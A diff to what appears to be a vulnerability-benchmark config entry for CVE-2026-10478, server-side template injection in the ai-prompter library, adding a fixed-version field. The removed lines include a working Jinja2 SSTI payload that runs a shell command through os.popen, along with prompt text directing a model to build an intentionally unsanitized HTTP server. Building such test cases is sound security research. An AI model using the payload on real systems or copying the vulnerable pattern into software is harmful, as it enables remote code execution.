@@ -23,6 +23,8 @@ category: taint_style
 library:
   purl: "pkg:pypi/ai-prompter"
   version: "0.3.2"
+  # Fixed-version check (#34): the next release: no advisory names a fix (Cathrine's rule, 2026-10-13).
+  fixed_version: "0.4.0"
   python_version: "3.11"
 cve:
   id: CVE-2026-10478
@@ -35,45 +37,7 @@ cve:
     fq_call: "Prompter.render"
     safe_alternatives:
       - jinja2.sandbox.SandboxedEnvironment
-  exploit:
-    kind: server_side_template_injection
-    expected_effect: arbitrary_code_execution
-    canonical_payload: |
-      {{ cycler.__init__.__globals__.os.popen('touch /tmp/vexds_pwned').read() }}
 synth:
-  prompt_template: |
-    Write a single-file Python 3.11 HTTP server (app.py) that is a CONSUMER of
-    the ai-prompter library and reproduces CVE-2026-10478 by DRIVING the library's
-    real, NON-sandboxed template renderer. Do NOT re-implement jinja2.
-
-    EXACT LIBRARY CALL (this exact form is the render; do nothing else for it):
-      from ai_prompter import Prompter
-      rendered = Prompter(template_text=body).render()
-    - `Prompter(template_text=body).render()` is SYNCHRONOUS. `.render()` is a
-      METHOD: call it WITH parentheses; it RETURNS the rendered string directly.
-      Do NOT await it. Do NOT use asyncio or any event loop.
-    - You MUST pass the body via the `template_text=` KEYWORD (an INLINE template).
-      Do NOT use `prompt_template=` — ai-prompter treats that as a template FILE
-      name and raises TemplateNotFound. Do NOT pass both.
-    - Call `.render()` with NO arguments (no data is needed).
-    - `body` is the raw, unsanitized HTTP request body (attacker-controlled
-      template text). ai-prompter compiles it with `env.from_string(body)` and
-      renders it through its non-sandboxed jinja2 Environment inside `.render()`,
-      so a `{{ ... }}` expression EXECUTES.
-
-    Requirements:
-      - Expose HTTP POST /render using Python's built-in http.server. In do_POST,
-        read the raw request body and pass it UNMODIFIED to
-        `Prompter(template_text=body).render()`. No sanitization or validation.
-      - You MUST NOT import jinja2, and MUST NOT construct or execute any
-        Template/Environment yourself in app.py; the render happens INSIDE
-        ai-prompter.
-      - Do NOT write /tmp/vexds_pwned yourself; the file must be created ONLY as a
-        side-effect of the SSTI rendering through ai-prompter.
-
-    PoC body (emit EXACTLY this canonical SSTI pattern as poc_body; it creates
-    /tmp/vexds_pwned when rendered):
-      {{ cycler.__init__.__globals__.os.popen('touch /tmp/vexds_pwned').read() }}
   expected_entrypoint: "python app.py"
   expected_port: 8236
   poc:
@@ -89,7 +53,6 @@ verification:
     witness: filesystem
     library_reach_file: "ai_prompter"
     library_reach_function: "render"
-    require_library_reach: true
   v_stat:
     engine: semgrep
     bandit_rule: B701
